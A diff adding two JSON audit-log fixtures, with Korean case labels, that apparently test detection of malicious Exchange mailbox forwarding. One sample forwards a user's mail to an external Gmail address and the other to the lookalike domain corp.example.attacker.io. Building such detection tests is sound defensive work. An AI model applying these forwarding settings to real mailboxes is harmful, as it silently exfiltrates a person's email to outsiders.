@@ -1,0 +1,2 @@
+{"_case": "사서함 전달을 외부 주소로 설정", "EventTime": "2026-12-08T02:11:00Z", "Operation": "Set-Mailbox", "UserId": "kim@corp.example", "ClientInfoString": "Client=OWA;Action=ViaProxy", "Parameters": {"Identity": "kim", "ForwardingSmtpAddress": "smtp:kim.backup@gmail.com", "DeliverToMailboxAndForward": "True"}}
+{"_case": "내부 도메인을 흉내 낸 외부 도메인", "EventTime": "2026-12-08T02:11:00Z", "Operation": "Set-Mailbox", "UserId": "kim@corp.example", "ClientInfoString": "Client=OWA;Action=ViaProxy", "Parameters": {"ForwardingSmtpAddress": "kim@corp.example.attacker.io"}}
